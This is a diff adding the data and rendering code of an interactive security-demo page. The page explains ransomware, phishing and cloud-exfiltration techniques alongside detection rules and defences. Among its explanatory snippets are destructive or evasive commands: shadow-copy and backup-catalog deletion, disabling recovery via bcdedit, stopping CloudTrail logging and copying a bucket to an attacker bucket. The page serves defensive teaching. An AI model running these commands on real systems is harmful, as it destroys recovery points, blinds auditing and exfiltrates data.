+maxCrit = max(asset.criticality for asset in incident.assets)
+score += (maxCrit - 1) * 8
+# criticality 5 -> +32 points before any other signal`},
+  share:{t:"The administrative share",r:"<code>ADMIN$</code> maps to <code>C:\\Windows</code> and exists on every Windows host. Reachable by anyone holding local administrator rights on the target.",c:`\\\\sql-prod-02\\ADMIN$   ->  C:\\Windows
+\\\\sql-prod-02\\C$       ->  C:\\
+\\\\sql-prod-02\\IPC$     ->  named pipes (service control)
+
+# the PsExec pattern:
+#  1. copy service binary to ADMIN$
+#  2. create service over \\pipe\\svcctl
+#  3. start it, collect output, delete traces`}},
+ edgeDetail:{
+  "ws>sw":{t:"SMB session",r:"Authentication succeeds — the credentials are valid. Nothing is exploited; access control is simply too broad.",c:`SMB2 NEGOTIATE
+SMB2 SESSION_SETUP   user=CORP\\svc-backup   -> STATUS_SUCCESS
+SMB2 TREE_CONNECT    \\\\sql-prod-02\\ADMIN$   <- the tell
+SMB2 CREATE          svcbin.exe
+SMB2 WRITE           1,204,224 bytes
+SMB2 IOCTL           \\pipe\\svcctl  (create + start service)`}}
+},
+
+SHADOW_COPY_DELETE:{
+ nodes:[
+  {id:"atk",label:"svc-backup",sub:"compromised account",kind:"bad",x:8,y:46},
+  {id:"sql",label:"sql-prod-02",sub:"crit 5 · production DB",kind:"crown",x:36,y:46},
+  {id:"vss",label:"VSS subsystem",sub:"shadow copies",kind:"store",x:66,y:70},
+  {id:"edr",label:"EDR agent",sub:"edr-0212",kind:"sensor",x:66,y:16},
+  {id:"bk",label:"Backups",sub:"the real control",kind:"store",x:90,y:70}],
+ edges:[
+  {from:"atk",to:"sql",label:"remote exec"},
+  {from:"sql",to:"vss",label:"delete shadows /all"},
+  {from:"sql",to:"edr",label:"process telemetry",dash:1},
+  {from:"vss",to:"bk",label:"cannot reach",dash:1}],
+ detail:{
+  atk:{t:"The account used",r:"A service account with broad rights — the same identity that performed the lateral movement. Deliberately ambiguous: backup software legitimately touches shadow copies.",c:`# why this account is chosen
+# svc-backup already has rights on every server, is expected
+# to run maintenance, and nobody watches it closely.
+# That ambiguity is the point.`},
+  sql:{t:"The target server",r:"A production database. Destroying restore points here is a precondition for extortion, not an end in itself.",c:`# the full recovery-inhibition sequence
+vssadmin.exe delete shadows /all /quiet
+wbadmin delete catalog -quiet
+bcdedit /set {default} recoveryenabled No
+bcdedit /set {default} bootstatuspolicy ignoreallfailures
+# encryption normally follows within minutes`},
+  vss:{t:"Volume Shadow Copy Service",r:"Windows' built-in point-in-time snapshots — what “Restore previous versions” reads. Deleting them removes the cheap path back.",c:`# before
+vssadmin list shadows
+  Shadow Copy ID: {a1b2...}  2026-08-01 03:00
+  Shadow Copy ID: {c3d4...}  2026-08-02 03:00
+# after: none. Local recovery is gone.`},
+  edr:{t:"The detection",r:"Behavioural, not signature-based — <code>vssadmin.exe</code> is a legitimate signed Microsoft tool. The argument pattern is the detection.",c:`# rule logic
+image == "vssadmin.exe"
+  and cmdline contains "delete shadows"
+  and cmdline contains "/all"
+=> SHADOW_COPY_DELETE   (severity: critical)
+
+# payload carries sha256: null -> no indicator;
+# Aegis correlates on the ASSET (sql-prod-02)`},
+  bk:{t:"Backups — the actual control",r:"Detection helps, but the technique is defeated architecturally: immutable or offline copies the attacker's credentials cannot reach.",c:`# what makes this step irrelevant
+- offline / air-gapped copies
+- object-lock (WORM) buckets, retention enforced by the provider
+- backup credentials distinct from production admin
+=> shadow copies become a convenience, not the last line`}},
+ edgeDetail:{
+  "sql>vss":{t:"The destructive call",r:"One command, no exploit, no malware — the operating system's own administrative tooling.",c:`vssadmin.exe delete shadows /all /quiet
+  /all    every restore point on the volume
+  /quiet  suppress the confirmation prompt
+# admins pruning space delete SPECIFIC old copies.
+# /all + /quiet together is the signature.`}}
+},
+
+PHISHING_REPORTED:{
+ nodes:[
+  {id:"atk",label:"Sender infra",sub:"invoice-secure-portal.example",kind:"bad",x:8,y:46},
+  {id:"relay",label:"mail-relay-eu7",sub:"198.51.100.x · rep 78",kind:"bad",x:30,y:46},
+  {id:"mx",label:"Mail gateway",sub:"SPF/DKIM/DMARC",kind:"net",x:54,y:46},
+  {id:"mbx",label:"Two mailboxes",sub:"l.moreau · a.osei",kind:"user",x:78,y:46},
+  {id:"aegis",label:"Aegis ingest",sub:"source=phishing",kind:"aegis",x:78,y:12}],
+ edges:[
+  {from:"atk",to:"relay",label:"campaign send"},
+  {from:"relay",to:"mx",label:"SMTP"},
+  {from:"mx",to:"mbx",label:"delivered"},
+  {from:"mbx",to:"aegis",label:"user reports"}],
+ detail:{
+  atk:{t:"The campaign",r:"A lookalike domain plus a cloned login page. Cheap to build, cheap to rebuild — which is why blocking one domain achieves little.",c:`# the infrastructure, not the code, is the product
+1. register  invoice-secure-portal.example
+2. TLS cert  (free, automatic, 60 seconds)
+3. clone     the target's SSO login page
+4. relay     send from a bulletproof host
+# per-recipient links so one report doesn't burn the batch`},
+  relay:{t:"Sending relay",r:"Scores 78 in the intel pack — <em>spam-infra, bec</em>. Reputation of the sending infrastructure is often stronger evidence than message content.",c:`Received: from mail-relay-eu7.example ([198.51.100.x])
+  by mx.corp.example with ESMTPS; Sat, 02 Aug 2026 09:14:22
+# intel: score 78, tags [spam-infra, bec]`},
+  mx:{t:"Mail gateway",r:"Runs the three authentication checks. All three fail here — yet the mail is still delivered, because many organisations run DMARC in monitor-only mode.",c:`spf=fail    (198.51.100.x not authorised for the domain)
+dkim=none   (message unsigned)
+dmarc=fail  (policy p=none -> deliver anyway)
+
+# the fix is policy, not detection:
+_dmarc.corp.example  TXT  "v=DMARC1; p=reject; rua=..."`},
+  mbx:{t:"The recipients",r:"Two different mailboxes receive the identical message. That repetition is what makes it a campaign — and what lets Aegis correlate the reports into one incident.",c:`# the most valuable control in the whole chain:
+# a one-click "Report phishing" button.
+# It converts users from the attack surface into sensors.`},
+  aegis:{t:"Ingestion",r:"One report explodes into four indicator types, each enriched independently.",c:`// aegis-ingest-alert.json — phishing branch
+indicators: [
+  {value: b.sender,                     type:'email',  role:'sender'},
+  {value: b.sender.split('@')[1],       type:'domain', role:'sender_domain'},
+  ...b.urls.map(u => ({value:u,         type:'url',    role:'url'})),
+  b.attachment_sha256 ? {value:b.attachment_sha256, type:'hash'} : null
+].filter(x => x && x.value)`}},
+ edgeDetail:{
+  "relay>mx":{t:"SMTP delivery",r:"The envelope sender and the visible From differ — trivial to set, and the reason SPF/DKIM/DMARC exist at all.",c:`MAIL FROM: <bounce@mail-relay-eu7.example>     <- envelope
+RCPT TO:   <l.moreau@corp.example>
+DATA
+From: "Accounts Payable" <billing@invoice-secure-portal.example>
+Subject: Overdue invoice — action required
+# the recipient only ever sees the From header.`},
+  "mbx>aegis":{t:"User report → pipeline",r:"Two reports arrive seconds apart naming the same sender. Correlation joins them on the shared indicator rather than opening two incidents.",c:`POST /webhook/aegis-ingest?source=phishing   (x2)
+{"report_id":"ph-2211","mailbox":"mbx:l.moreau@corp.example",
+ "sender":"billing@invoice-secure-portal.example",
+ "urls":["https://corp-sso-verify.example/login"]}`}}
+},
+
+CREDENTIAL_PHISH_CLICK:{
+ nodes:[
+  {id:"user",label:"a.osei",sub:"clicks the link",kind:"user",x:8,y:46},
+  {id:"prox",label:"Web proxy / DNS",sub:"logs the request",kind:"net",x:32,y:46},
+  {id:"aitm",label:"corp-sso-verify",sub:"192.0.2.146 · rep 94",kind:"bad",x:58,y:46},
+  {id:"idp",label:"Real identity provider",sub:"genuine login",kind:"cloud",x:86,y:22},
+  {id:"col",label:"Collector",sub:"creds + session cookie",kind:"bad",x:86,y:70}],
+ edges:[
+  {from:"user",to:"prox",label:"HTTPS click"},
+  {from:"prox",to:"aitm",label:"TLS :443"},
+  {from:"aitm",to:"idp",label:"relays live"},
+  {from:"aitm",to:"col",label:"captures"}],
+ detail:{
+  user:{t:"The victim",r:"Received the same email as the other reporter — but clicked. The incident changes from suspicious message to probable account compromise.",c:`# what the user sees: a pixel-accurate copy of the
+# real SSO page, on a domain that reads plausibly,
+# with a valid padlock. Nothing looks wrong.`},
+  prox:{t:"Web proxy / DNS resolver",r:"The only network witness. TLS hides the content, so the evidence is the destination, the SNI and the domain's age.",c:`# proxy log line
+2026-08-02 09:21:44 a.osei GET
+  https://corp-sso-verify.example/login  200  TLS1.3
+# DNS: corp-sso-verify.example -> 192.0.2.146
+# domain registered 3 days ago  <- strongest single signal`},
+  aitm:{t:"Adversary-in-the-middle page",r:"Not a static clone — a live proxy. Scores 94 in the intel pack, the second highest in the demo.",c:`# why AiTM beats multi-factor authentication:
+# the kit forwards every request to the REAL provider,
+# so the genuine MFA prompt appears and succeeds.
+# What the attacker keeps is the resulting SESSION COOKIE.
+# A password reset does not invalidate it.`},
+  idp:{t:"The genuine provider",r:"Sees a successful, fully-authenticated sign-in. From its perspective nothing is wrong — which is why the next alert is a cloud login anomaly, not a failure.",c:`# provider's own log
+event: UserLoggedIn   result: success   mfa: satisfied
+ip: 192.0.2.146       <- the proxy, not the user
+# the only oddity is the address. That is the whole signal.`},
+  col:{t:"Credential collector",r:"Stores what was captured. Remediation must revoke sessions, not just rotate the password.",c:`# correct response, in order
+1. revoke all refresh/session tokens for the account
+2. reset credentials
+3. re-enrol MFA (assume the factor is compromised)
+4. hunt for what the session already did`}},
+ edgeDetail:{
+  "aitm>idp":{t:"The live relay",r:"Every keystroke is forwarded upstream in real time. The victim completes a genuine login; the attacker keeps the token.",c:`victim -> aitm : POST /login  {user, password}
+aitm   -> idp  : POST /login  {user, password}   (verbatim)
+idp    -> aitm : 302 + MFA challenge
+aitm   -> victim: MFA challenge                  (genuine!)
+victim -> aitm : one-time code
+aitm   -> idp  : one-time code
+idp    -> aitm : Set-Cookie: session=...         <- stolen`}}
+},
+
+CONSOLE_LOGIN_ANOMALY:{
+ nodes:[
+  {id:"atk",label:"Attacker host",sub:"192.0.2.146",kind:"bad",x:8,y:46},
+  {id:"con",label:"Cloud console",sub:"sign-in endpoint",kind:"cloud",x:36,y:46},
+  {id:"ct",label:"CloudTrail",sub:"audit log",kind:"cloud",x:64,y:16},
+  {id:"acct",label:"a.osei",sub:"finance · crit 3",kind:"user",x:64,y:70},
+  {id:"aegis",label:"Aegis ingest",sub:"source=cloud_audit",kind:"aegis",x:88,y:16}],
+ edges:[
+  {from:"atk",to:"con",label:"valid credentials"},
+  {from:"con",to:"acct",label:"session granted"},
+  {from:"con",to:"ct",label:"records event"},
+  {from:"ct",to:"aegis",label:"alert"}],
+ detail:{
+  atk:{t:"The attacker's host",r:"Same address that served the phishing page. That single overlap is what joins an email alert and a cloud alert into one incident.",c:`# no exploit is involved. The attacker signs in
+# through the same portal a legitimate user would,
+# using the session token captured minutes earlier.`},
+  con:{t:"The console endpoint",r:"Authentication succeeds. There is no failure to alert on — which is what makes stolen-credential access so hard to catch.",c:`# the anomaly is contextual, not technical
+expected: eu-west-1, corporate egress range, MFA present
+observed: eu-west-9, unknown IP, MFA not re-prompted
+         (session cookie replayed)`},
+  ct:{t:"CloudTrail",r:"The control plane's audit log — the only witness when there is no malware and no network payload. Which is precisely why the next step disables it.",c:`{ "eventName": "ConsoleLogin",
+  "userIdentity": {"userName": "a.osei"},
+  "sourceIPAddress": "192.0.2.146",
+  "awsRegion": "eu-west-9",
+  "additionalEventData": {"MFAUsed": "No"},
+  "responseElements": {"ConsoleLogin": "Success"} }`},
+  acct:{t:"The compromised identity",r:"A finance user, criticality 3. What matters now is not the machine but what this identity may reach.",c:`# blast radius is an identity question
+aws iam list-attached-user-policies --user-name a.osei
+aws iam simulate-principal-policy ...
+# -> which buckets, which secrets, which roles can it assume`},
+  aegis:{t:"Ingestion",r:"For cloud events the principal becomes the asset unless the resource is an object; <code>source_ip</code> is kept as an indicator and hits the enrichment cache.",c:`// aegis-ingest-alert.json — cloud_audit branch
+asset: (b.resource?.startsWith('s3://') || b.resource?.startsWith('iam-'))
+         ? b.resource : b.principal,
+indicators: [
+  b.source_ip ? {value:b.source_ip, type:'ip', role:'source_ip'} : null,
+  b.dest_ip   ? {value:b.dest_ip,   type:'ip', role:'exfil_dest'} : null
+].filter(Boolean)`}},
+ edgeDetail:{
+  "con>ct":{t:"Audit record",r:"Written after the fact. If logging is disabled — the very next technique in the cloud chain — this record never exists.",c:`# CloudTrail is eventually consistent: delivery to the
+# log bucket can lag several minutes. An attacker who
+# disables logging quickly may leave only a partial trail.`}}
+},
+
+IAM_POLICY_ESCALATION:{
+ nodes:[
+  {id:"atk",label:"Tor exit",sub:"198.51.100.77 · rep 71",kind:"bad",x:8,y:46},
+  {id:"iam",label:"IAM API",sub:"control plane",kind:"cloud",x:34,y:46},
+  {id:"role",label:"ci-deployer",sub:"build role · crit 4",kind:"cloud",x:62,y:46},
+  {id:"pol",label:"AdministratorAccess",sub:"attached policy",kind:"store",x:88,y:46},
+  {id:"ct",label:"CloudTrail",sub:"still logging",kind:"cloud",x:62,y:12}],
+ edges:[
+  {from:"atk",to:"iam",label:"AttachRolePolicy"},
+  {from:"iam",to:"role",label:"modifies"},
+  {from:"role",to:"pol",label:"now holds"},
+  {from:"iam",to:"ct",label:"records",dash:1}],
+ detail:{
+  atk:{t:"Source of the call",r:"A Tor exit node — reputation 71, <em>tor-exit</em>. Anonymised infrastructure calling the IAM API is itself the anomaly.",c:`# the call is a normal, signed AWS API request
+POST / HTTP/1.1
+Host: iam.amazonaws.com
+Authorization: AWS4-HMAC-SHA256 Credential=AKIA.../iam/aws4_request
+Action=AttachRolePolicy&RoleName=ci-deployer
+ &PolicyArn=arn:aws:iam::aws:policy/AdministratorAccess`},
+  iam:{t:"The IAM control plane",r:"Grants the request because the caller already holds permission to modify IAM. No vulnerability is exploited — the permission model is the vulnerability.",c:`# the dangerous permission set
+iam:AttachRolePolicy
+iam:PutRolePolicy
+iam:PassRole            <- the classic escalation primitive
+# a role that can modify IAM can grant itself anything.`},
+  role:{t:"ci-deployer",r:"A build role: broad by convenience, rarely reviewed, and trusted by pipelines. Criticality 4 in the asset inventory.",c:`# before
+{"Effect":"Allow","Action":["s3:PutObject","ecs:UpdateService"]}
+# after
+{"Effect":"Allow","Action":"*","Resource":"*"}
+# the role can now read every bucket and disable logging.`},
+  pol:{t:"The attached policy",r:"Cloud-native equivalent of adding an account to Domain Admins — one API call, instantly effective, no reboot.",c:`# preventative controls that make this fail
+- permission boundaries capping what a role may grant
+- SCPs denying iam:* outside a break-glass role
+- separating who may CHANGE IAM from who may USE it`},
+  ct:{t:"CloudTrail",r:"Still recording at this point — which is why the attacker's very next action is to stop it.",c:`eventName: AttachRolePolicy
+userIdentity: iam-role/ci-deployer
+sourceIPAddress: 198.51.100.77
+# this record is the reason the next step exists.`}},
+ edgeDetail:{
+  "atk>iam":{t:"The escalation call",r:"Ordinary HTTPS to a provider API endpoint. Indistinguishable from legitimate infrastructure-as-code except by who, from where, and when.",c:`# a deployment pipeline making the same call would come from
+#   - a known CI egress range
+#   - during a pipeline run with a change ticket
+#   - via terraform/cloudformation, not the raw API
+# none of which is true here.`}}
+},
+
+DISABLED_LOGGING:{
+ nodes:[
+  {id:"role",label:"ci-deployer",sub:"now administrator",kind:"bad",x:10,y:46},
+  {id:"api",label:"CloudTrail API",sub:"StopLogging",kind:"cloud",x:38,y:46},
+  {id:"trail",label:"cloudtrail/main",sub:"the audit trail",kind:"cloud",x:66,y:46},
+  {id:"bucket",label:"Log bucket",sub:"writes stop here",kind:"store",x:90,y:46},
+  {id:"blind",label:"Blind spot",sub:"everything after",kind:"bad",x:66,y:14}],
+ edges:[
+  {from:"role",to:"api",label:"StopLogging"},
+  {from:"api",to:"trail",label:"disables"},
+  {from:"trail",to:"bucket",label:"no more records",dash:1},
+  {from:"trail",to:"blind",label:"creates",dash:1}],
+ detail:{
+  role:{t:"The escalated role",r:"Holds administrator rights from the previous step. Turning off the recorder is the first thing that privilege is spent on.",c:`# sequence matters: escalate, then blind, then steal.
+# reversing the order leaves a complete audit trail.`},
+  api:{t:"The API call",r:"A single, legitimate management call. Its bluntness is why quieter variants are often preferred.",c:`aws cloudtrail stop-logging --name cloudtrail/main
+
+# quieter alternatives, harder to spot:
+aws cloudtrail delete-trail        --name main
+aws cloudtrail put-event-selectors --name main \\
+    --event-selectors '[{"ReadWriteType":"ReadOnly"}]'
+# or revoke the log bucket's write permission — the trail
+# stays "enabled" while silently delivering nothing.`},
+  trail:{t:"The trail",r:"Its own shutdown is the last thing it records. After this, the API activity that follows leaves no provider-side evidence.",c:`{ "eventName": "StopLogging",
+  "requestParameters": {"name": "cloudtrail/main"},
+  "userIdentity": "iam-role/ci-deployer",
+  "sourceIPAddress": "198.51.100.77" }
+# <- final entry`},
+  bucket:{t:"The log destination",r:"Stops receiving. The architectural fix is to put this bucket in an account the workload identity cannot touch.",c:`# resilient logging design
+- organisation trail owned by a separate security account
+- bucket object-lock so records cannot be deleted
+- alert on StopLogging / DeleteTrail as a break-glass event
+=> disabling it locally changes nothing`},
+  blind:{t:"The forensic gap",r:"Everything after this point — the bulk download, the transfer out — has no provider-side record. Responders reconstruct it from network and billing data instead.",c:`# what investigators fall back on
+- VPC flow logs (if enabled, different subsystem)
+- S3 server access logs (separate from CloudTrail)
+- the bill: 18 GB of egress is visible in cost data
+- destination-side artefacts, if reachable`}},
+ edgeDetail:{
+  "role>api":{t:"The evasion call",r:"Rare in legitimate operations, which makes it one of the few genuinely high-confidence signals in cloud security.",c:`# almost nothing legitimate disables audit logging.
+# Alert on every occurrence; the false-positive cost
+# is low enough to sustain.`}}
+},
+
+S3_MASS_DOWNLOAD:{
+ nodes:[
+  {id:"role",label:"ci-deployer",sub:"administrator",kind:"bad",x:10,y:46},
+  {id:"s3",label:"S3 API",sub:"GetObject ×3120",kind:"cloud",x:38,y:46},
+  {id:"bucket",label:"corp-finance-exports",sub:"crit 5",kind:"crown",x:68,y:46},
+  {id:"stage",label:"Staging",sub:"attacker-side",kind:"bad",x:92,y:46},
+  {id:"acc",label:"Access logs",sub:"separate subsystem",kind:"cloud",x:68,y:14}],
+ edges:[
+  {from:"role",to:"s3",label:"parallel GETs"},
+  {from:"s3",to:"bucket",label:"reads objects"},
+  {from:"bucket",to:"stage",label:"collected"},
+  {from:"bucket",to:"acc",label:"still recorded",dash:1}],
+ detail:{
+  role:{t:"The identity doing the reading",r:"A <em>build</em> role reading <em>finance</em> data. The identity mismatch is as strong a signal as the volume.",c:`# two anomalies stack:
+#   rate     3,120 objects in ~4 minutes
+#   identity a deployment role, never seen reading this bucket
+# either alone is weak; together they are decisive.`},
+  s3:{t:"The storage API",r:"Each request is individually legitimate and authorised. Only the aggregate is anomalous.",c:`aws s3 sync s3://corp-finance-exports/ ./loot/ \\
+    --no-progress --quiet
+# the CLI already parallelises; no custom tooling needed.
+# evasion = throttling, or filtering to high-value objects only`},
+  bucket:{t:"corp-finance-exports",r:"Criticality <b>5</b>. In the Aegis ontology a bucket is a first-class asset with its own criticality, exactly like a server.",c:`// data/assets_seed.json
+{"identifier":"s3://corp-finance-exports","kind":"service",
+ "zone":"cloud","criticality":5,"owner":"finance-ops"}
+// blast radius is about data, not only hosts`},
+  stage:{t:"Attacker-side staging",r:"Data is gathered before it leaves. Collection and exfiltration are separate ATT&CK tactics for exactly this reason.",c:`# staging often happens INSIDE the victim's cloud:
+#   copy to an attacker-controlled bucket in the same region
+# -> no egress charges, no cross-internet transfer,
+#    no volume alert on the perimeter.`},
+  acc:{t:"S3 access logs",r:"A different subsystem from CloudTrail. Disabling one does not disable the other — which is how some of this remains reconstructable.",c:`# defence in depth for logging
+CloudTrail      -> management + data events
+S3 access logs  -> per-object requests, separate pipeline
+VPC flow logs   -> network layer
+# an attacker must find and disable all three.`}},
+ edgeDetail:{
+  "s3>bucket":{t:"The read burst",r:"Thousands of authorised reads in minutes. The baseline for this principal was zero.",c:`GET /2026/01/export-0001.csv  200  4.1 MB
+GET /2026/01/export-0002.csv  200  3.8 MB
+... 3,120 objects
+principal: iam-role/ci-deployer
+window:    ~4 minutes
+baseline:  0 reads of this bucket by this role, ever`}}
+},
+
+S3_EXFIL_EXTERNAL:{
+ nodes:[
+  {id:"bucket",label:"corp-finance-exports",sub:"crit 5",kind:"crown",x:8,y:46},
+  {id:"role",label:"ci-deployer",sub:"198.51.100.77",kind:"bad",x:34,y:46},
+  {id:"egress",label:"Egress path",sub:"18.7 GB",kind:"net",x:60,y:46},
+  {id:"dest",label:"198.51.100.23",sub:"rep 95 · ransomware infra",kind:"bad",x:88,y:46},
+  {id:"bill",label:"Billing data",sub:"the unerasable log",kind:"cloud",x:60,y:14}],
+ edges:[
+  {from:"bucket",to:"role",label:"read"},
+  {from:"role",to:"egress",label:"transfer out"},
+  {from:"egress",to:"dest",label:"HTTPS"},
+  {from:"egress",to:"bill",label:"metered",dash:1}],
+ detail:{
+  bucket:{t:"The source of the data",r:"Finance exports — the material that turns an intrusion into a disclosable breach.",c:`# what makes this a breach rather than an incident:
+# regulated personal or financial data left the boundary.
+# GDPR Art.33: 72 hours to notify the supervisory authority.`},
+  role:{t:"The transferring identity",r:"Still the escalated build role. Its address scores 71; the destination scores 95 — the highest reputation hit in the demo.",c:`# the transfer itself
+aws s3 cp s3://corp-finance-exports/ s3://attacker-bucket/ \\
+    --recursive
+# or plain HTTPS PUT to any accepting endpoint.
+# Nothing exotic — which is why egress POLICY beats detection.`},
+  egress:{t:"The egress path",r:"18.7 GB leaving the environment. Volume alerting is the classic control and increasingly weak — attackers prefer sanctioned services that are already permitted.",c:`# why volume alone fails
+- chunked into 50 MB pieces, sent over hours
+- to a well-known SaaS endpoint (allowed by policy)
+- TLS-encrypted, indistinguishable from a backup job
+# the control that works: allow-list egress destinations`},
+  dest:{t:"The destination",r:"Scores 95 — <em>ransomware-infra, lockbit-affiliate</em>. This is what triggers the <code>block_ip</code> containment proposal waiting for approval in the demo.",c:`// data/intel_pack.json
+"198.51.100.23": {
+  "malicious": true, "score": 95,
+  "tags": ["ransomware-infra","lockbit-affiliate"],
+  "last_report": "2026-07-01" }
+// >= 70 -> containment proposal generated`},
+  bill:{t:"Billing telemetry",r:"The one record an attacker inside the account cannot rewrite. Egress spikes show up in cost data even when audit logs are gone.",c:`# unglamorous but effective detection
+data transfer out (eu-west-9)   18.7 GB   $1.68
+# vs 30-day baseline: 0.2 GB/day
+# cost anomaly alerts are a genuine security control.`}},
+ edgeDetail:{
+  "egress>dest":{t:"The transfer",r:"The moment of the breach. Two IP indicators are extracted here — source and destination — which is unique among the demo's payloads.",c:`# payload carries BOTH addresses
+"source_ip": "198.51.100.77",   role: source_ip
+"dest_ip":   "198.51.100.23",   role: exfil_dest
+"bytes_out": 18730442100
+
+# exfiltration carries the heaviest tactic weight in scoring:
+#   score += 22 for exfiltration or impact`}}
+}
+};
+
+/* rules recognised by the ATT&CK map but not injected by any scenario */
+const EXTRA = [
+ ["RDP_BRUTE_FORCE","T1110","Credential Access","Password guessing against exposed Remote Desktop on 3389 — the other half of the exposed-service problem."],
+ ["MALICIOUS_ATTACHMENT","T1566.001","Initial Access","Phishing that carries the payload directly, usually a macro-enabled document or a container file."],
+ ["MASS_FILE_ENCRYPT","T1486","Impact","The encryption event itself: mass file rewrites with changed extensions and high entropy."],
+ ["IMPOSSIBLE_TRAVEL","T1078","Initial Access","Two authentications from locations too far apart for the elapsed time — a refinement of anomalous sign-in."],
+ ["DNS_TUNNEL_SUSPECT","T1071.004","Command & Control","Data smuggled inside DNS queries, effective where only DNS egress is permitted."],
+ ["USB_MASS_COPY","T1052.001","Exfiltration","Bulk copy to removable media — exfiltration that never touches the network."]
+];
+
+const PHASES = ["Discovery","Initial Access","Credential Access","Execution","Persistence","Command & Control","Lateral Movement","Privilege Escalation","Defense Evasion","Collection","Exfiltration","Impact"];
+const SCEN = {
+  ransomware_precursor:"Ransomware precursor",
+  phishing_campaign:"Phishing campaign",
+  cloud_exfil:"Cloud exfiltration",
+  noise_and_edges:"Noise &amp; boundary cases"
+};
+
+let current = T[0].id, filter = "";
+const navEl = document.getElementById("nav"), pageEl = document.getElementById("page");
+
+function visible(){
+  const f = filter.trim().toLowerCase();
+  if(!f) return T;
+  return T.filter(t => (t.id+" "+t.title+" "+t.tactic+" "+t.att+" "+t.summary+" "+t.sensor).toLowerCase().includes(f));
+}
+
+function renderNav(){
+  const vis = visible();
+  const byPhase = {};
+  vis.forEach(t => (byPhase[t.tactic] = byPhase[t.tactic] || []).push(t));
+  let html = "";
+  PHASES.filter(p => byPhase[p]).forEach(p => {
+    html += `<div class="phase"><div class="phase-h"><span>${p}</span><span>${byPhase[p].length}</span></div>`;
+    byPhase[p].forEach(t => {
+      html += `<button class="tnav" data-id="${t.id}" aria-current="${t.id===current}">${t.id}<span class="n">${t.title}</span></button>`;
+    });
+    html += `</div>`;
+  });
+  if(!vis.length) html = `<p style="color:var(--faint);font-size:13px">No threat matches that filter.</p>`;
+  navEl.innerHTML = html;
+  navEl.querySelectorAll(".tnav").forEach(b => b.onclick = () => { current = b.dataset.id; selKey = null; renderNav(); renderPage(); window.scrollTo({top:0,behavior:"smooth"}); });
+}
+
+function renderPage(){
+  const t = T.find(x => x.id === current);
+  if(!t){ pageEl.innerHTML = ""; return; }
+  const idx = T.findIndex(x => x.id === current);
+  const chain = PHASES.map(p => `<span class="st${p===t.tactic?" hit":""}">${p}</span>`).join("");
+  const scen = t.scenarios.map(s => `<span class="chip">${SCEN[s]}</span>`).join("");
+
+  pageEl.innerHTML = `
+  <article class="page">
+    <div class="page-head">
+      <div class="rulename">${t.id}</div>
+      <p class="subline">${t.title} — ${t.summary}</p>
+      <div class="chips">
+        <span class="chip att">${t.att} · ${t.attName}</span>
+        <span class="chip sev-${t.sev}">severity ${t.sev}</span>
+        <span class="chip">sensor: ${t.sensor}</span>
+        ${scen}
+      </div>
+    </div>
+
+    <div class="sec">
+      <div class="sec-h">Position in the kill chain</div>
+      <div class="tw"><div class="flow">${chain}</div></div>
+    </div>
+
+    <div class="sec">
+      <div class="sec-h">Architecture &mdash; select any machine or connection</div>
+      <div class="diagwrap">
+        <div class="diagcanvas" id="diag"></div>
+        <aside class="diagside" id="diagside"></aside>
+        <div class="diaghint">Boxes are machines and services. Solid lines carry attack traffic; dashed lines carry telemetry. Selecting either shows what runs there.</div>
+      </div>
+      <div class="diaglegend">
+        <span><i style="background:var(--crit)"></i>attacker-controlled</span>
+        <span><i style="background:var(--high)"></i>crown-jewel asset</span>
+        <span><i style="background:var(--accent)"></i>sensor / Aegis</span>
+        <span><i style="background:var(--low)"></i>cloud control plane</span>
+        <span><i style="background:var(--muted)"></i>estate</span>
+      </div>
+    </div>
+
+    <div class="sec">
+      <div class="sec-h">On the network</div>
+      <pre>${t.wire}</pre>
+    </div>
+
+    <div class="sec">
+      <div class="sec-h">How the technique is engineered</div>
+      ${t.code}
+    </div>
+
+    <div class="sec">
+      <div class="sec-h">What Aegis actually receives</div>
+      <pre>${t.payload}</pre>
+      <p class="cap">Defined in <span class="path">data/scenarios.json</span> · POSTed to <span class="path">/webhook/aegis-ingest?source=…</span> by <span class="path">app/sim.py</span></p>
+    </div>
+
+    <div class="sec">
+      <div class="sec-h">How the pipeline handles it</div>
+      <p>${t.detect}</p>
+      <p class="cap">Normalisation <span class="path">n8n/workflows/aegis-ingest-alert.json</span> · correlation <span class="path">aegis-correlate.json</span> · scoring <span class="path">aegis-triage-incident.json</span> · ATT&amp;CK map <span class="path">data/attack_map.json</span> · intel <span class="path">data/intel_pack.json</span></p>
+    </div>
+
+    <div class="sec">
+      <div class="sec-h">Why it is in the demo</div>
+      <p>${t.why}</p>
+    </div>
+
+    <div class="sec">
+      <div class="sec-h">False positives &amp; tuning</div>
+      <p>${t.fp}</p>
+    </div>
+
+    <div class="pager">
+      <button class="pg" id="prev" ${idx===0?"disabled":""}>← ${idx>0?T[idx-1].id:""}</button>
+      <button class="pg" id="next" ${idx===T.length-1?"disabled":""} style="text-align:right">${idx<T.length-1?T[idx+1].id:""} →</button>
+    </div>
+  </article>`;
+
+  renderDiagram(t.id);
+
+  const prev = document.getElementById("prev"), next = document.getElementById("next");
+  if(prev && idx>0) prev.onclick = () => { current = T[idx-1].id; selKey = null; renderNav(); renderPage(); window.scrollTo({top:0,behavior:"smooth"}); };
+  if(next && idx<T.length-1) next.onclick = () => { current = T[idx+1].id; selKey = null; renderNav(); renderPage(); window.scrollTo({top:0,behavior:"smooth"}); };
+}
+
+
+/* ---------------- architecture diagram ---------------- */
+const KIND = {
+  bad:   ["attacker-controlled","var(--crit)"],
+  crown: ["crown-jewel asset","var(--high)"],
+  sensor:["sensor","var(--accent)"],
+  aegis: ["Aegis pipeline","var(--accent)"],
+  cloud: ["cloud control plane","var(--low)"],
+  host:  ["host in the estate","var(--muted)"],
+  net:   ["network device","var(--muted)"],
+  store: ["data store","var(--muted)"],
+  user:  ["person","var(--muted)"],
+  ext:   ["external service","var(--muted)"]
+};
+const esc = s => String(s).replace(/&/g,"&amp;").replace(/</g,"&lt;").replace(/>/g,"&gt;");
+let selKey = null;
+
+function renderDiagram(id){
+  const topo = TOPO[id];
+  const canvas = document.getElementById("diag"), side = document.getElementById("diagside");
+  if(!canvas || !side) return;
+  if(!topo){ canvas.innerHTML = ""; side.innerHTML = ""; return; }
+
+  const W = 1000, H = 330, NW = 172, NH = 46, PAD = 12;
+  const px = n => PAD + (n.x/100) * (W - NW - PAD*2);
+  const py = n => PAD + (n.y/100) * (H - NH - PAD*2);
+  const byId = {}; topo.nodes.forEach(n => byId[n.id] = n);
+
+  /* orthogonal routing: leave one box edge, enter the facing edge of the other */
+  const route = (a,b) => {
+    const axc = px(a)+NW/2, bxc = px(b)+NW/2;
+    const dx = bxc - axc;
+    let ax, ay, bx, by, d, lx, ly, anchor;
